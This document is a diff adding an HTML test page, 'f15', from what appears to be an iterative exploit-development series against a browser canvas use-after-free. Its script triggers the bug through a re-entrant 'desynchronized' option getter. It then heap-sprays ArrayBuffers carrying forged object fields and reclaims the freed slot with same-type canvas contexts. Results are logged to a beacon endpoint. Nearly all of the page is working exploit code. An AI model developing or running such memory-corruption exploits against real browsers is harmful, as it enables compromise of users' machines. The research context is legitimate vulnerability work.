@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>f15 — AB-reclaim interference test (same-type reclaim as instrument)</title>
+<style>
+  html, body { margin: 0; background: #0b0f14; color: #c8e6c9; font: 13px/1.5 ui-monospace, Menlo, Consolas, monospace; }
+  #wrap { padding: 12px; }
+  button { font: inherit; padding: 10px 22px; background: #063; color: #cfc; border: 1px solid #0a6; border-radius: 6px; }
+  pre { white-space: pre-wrap; word-break: break-word; }
+</style>
+</head>
+<body>
+<div id="wrap">
+  <h2>f15 — does AB(768) reclaim occupy the freed ctx slot?</h2>
+  <p>f12–f14 exhausted read-based discriminators: in BOTH trigger families the
+     dangling state is null/unmapped without reclaim, so any deref crashes in the
+     no-reclaim case and crash signatures prove nothing. Reframe: same-type
+     reclaim (f11, 53/53) is the instrument that makes reads safe. If AB(768)
+     reclaim takes the freed slot FIRST, the later same-type spray cannot reclaim
+     it, and the dangling read follows our forged bytes (SEGV). If the slot stays
+     free, same-type reclaim happens and the read is safe.
+     <b>K</b>: UAF → 200×AB(768) forge +168=0x4141414141 cap1/size1 → 100 same-type
+     ctxs → getLineDash: SEGV = AB reclaim confirmed; safe floats = inert.
+     <b>L</b>: control: UAF → 100 same-type ctxs → getLineDash: safe expected.</p>
+  <button id="run" type="button">RUN f15 (arm from ?arm=, default L)</button>
+  <pre id="out">idle</pre>
+</div>
+<script>
+'use strict';
+var out = document.getElementById('out');
+function B(s) {
+  try { new Image().src = '/beacon/F15-' + encodeURIComponent(String(s).slice(0, 400)) + '?d=' + Date.now(); } catch (e) {}
+  out.textContent += s + '\n';
+}
+function setU64(dv, off, lo, hi) { dv.setUint32(off, lo, true); dv.setUint32(off + 4, hi, true); }
+function sameTypeSpray(n) {
+  var list = [];
+  for (var i = 0; i < n; i++) {
+    var sc = document.createElement('canvas');
+    sc.width = 1; sc.height = 1;
+    var sctx = sc.getContext('2d');
+    sctx.setLineDash([i + 0.1, i + 0.2]);
+    list.push(sctx);
+  }
+  return list;
+}
+function run() {
+  out.textContent = '';
+  var m = /[?&]arm=([KL])/.exec(location.search);
+  var arm = m ? m[1] : 'L';
+  B('F15-START arm=' + arm);
+
+  /* ---- trigger: f11 desync spelling ---- */
+  var c = document.createElement('canvas');
+  c.width = 1; c.height = 1;
+  var inner = null, runs = 0;
+  var opts = {};
+  Object.defineProperty(opts, 'desynchronized', {
+    configurable: true,
+    get: function () {
+      runs++;
+      if (runs === 1) inner = c.getContext('2d');
+      return false;
+    }
+  });
+  var outer = null;
+  try { outer = c.getContext('2d', opts); } catch (e) { outer = null; }
+  if (!inner || outer === inner) { B('F15-NO-UAF ' + JSON.stringify({ runs: runs })); return; }
+  B('F15-UAF ok');
+
+  /* ---- phase 1: candidate AB reclaim (arm K only) ---- */
+  if (arm === 'K') {
+    for (var f = 0; f < 600; f++) new ArrayBuffer(16);
+    var abs = [];
+    for (var i = 0; i < 200; i++) {
+      var ab = new ArrayBuffer(768);
+      var dv = new DataView(ab);
+      setU64(dv, 168, 0x41414141, 0x00000041);
+      dv.setUint32(176, 1, true);
+      dv.setUint32(180, 1, true);
+      abs.push(ab);
+    }
+    B('F15-AB-SPRAY ' + abs.length);
+  }
+
+  /* ---- phase 2: same-type reclaim instrument ---- */
+  var spray = sameTypeSpray(100);
+  B('F15-SAME-SPRAY ' + spray.length);
+
+  /* ---- read: safe iff same-type reclaimed the slot ---- */
+  var dash = null, err = null;
+  try { dash = inner.getLineDash(); } catch (e) { err = String(e).slice(0, 120); }
+  B('F15-RESULT arm=' + arm + ' ' + JSON.stringify({
+    dash: dash ? dash.slice(0, 4) : null, err: err
+  }));
+  B('F15-DONE arm=' + arm);
+}
+document.getElementById('run').addEventListener('click', run);
+B('F15-READY arm-default=L');
+</script>
+</body>
+</html>
